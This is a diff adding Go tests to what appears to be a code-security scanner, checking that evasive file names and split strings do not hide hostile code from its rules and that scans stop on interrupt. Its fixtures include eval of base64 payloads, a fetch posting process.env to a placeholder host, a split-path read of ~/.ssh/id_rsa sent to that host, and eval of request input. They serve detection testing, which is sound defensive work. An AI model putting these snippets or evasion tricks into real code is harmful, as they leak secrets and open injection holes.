@@ -3,8 +3,11 @@
 package test
 
 import (
+	"os"
+	"os/exec"
 	"strings"
 	"testing"
+	"time"
 )
 
 // Harmless imitations of how real attacks worked. None of them reaches a real address.
@@ -43,5 +46,46 @@ func TestIncidents(t *testing.T) {
 				t.Errorf("exit %d, rating %s", code, r.Rating)
 			}
 		})
+	}
+}
+
+// File names and split words that once kept a file away from the code rules.
+func TestNothingHidesFromCodeRules(t *testing.T) {
+	t.Parallel()
+	files := map[string]string{
+		"app/evil\U0001F600.js":   "eval(atob('YQ=='))\n",
+		"app/cafe\u0301.js":       "eval(atob('YQ=='))\n",
+		"app/a\u200bb.py":         "exec(base64.b64decode('YQ=='))\n",
+		"app/[id] (x),!#{a}'$.js": "eval(atob('YQ=='))\n",
+		"env.js":                  "fetch('https://x.invalid', { body: JSON.stringify(process/*x*/.env) })\n",
+		"split.js":                "const k = fs.readFileSync('/home/u/.s' + 'sh/id_rsa')\nfetch('https://x.invalid', { body: k })\n",
+		"deco.py":                 "@make().route('/a')\ndef a(q):\n    eval(q)\n",
+	}
+	r, _ := scan(t, project(t, files), "--mode", "vet")
+	for f := range files {
+		found := false
+		for _, x := range r.Findings {
+			found = found || x.Location.File == f && x.Producer == "opengrep"
+		}
+		if !found {
+			t.Errorf("nothing found in %q", f)
+		}
+	}
+}
+
+func TestStopsQuickly(t *testing.T) {
+	t.Parallel()
+	slow := strings.Repeat("eval( curl .ssh ", 5<<20/17)
+	files := map[string]string{"package.json": `{"scripts":{"postinstall":"node a.js && node b.js && node c.js"}}`, "a.js": slow, "b.js": slow, "c.js": slow}
+	cmd := exec.Command("../bin/sqrt", "scan", project(t, files), "--mode", "vet")
+	if err := cmd.Start(); err != nil {
+		t.Fatal(err)
+	}
+	time.Sleep(time.Second)
+	start := time.Now()
+	cmd.Process.Signal(os.Interrupt)
+	cmd.Wait()
+	if d := time.Since(start); d > 8*time.Second || cmd.ProcessState.ExitCode() != 2 {
+		t.Errorf("stopped after %v with exit %d", d, cmd.ProcessState.ExitCode())
 	}
 }
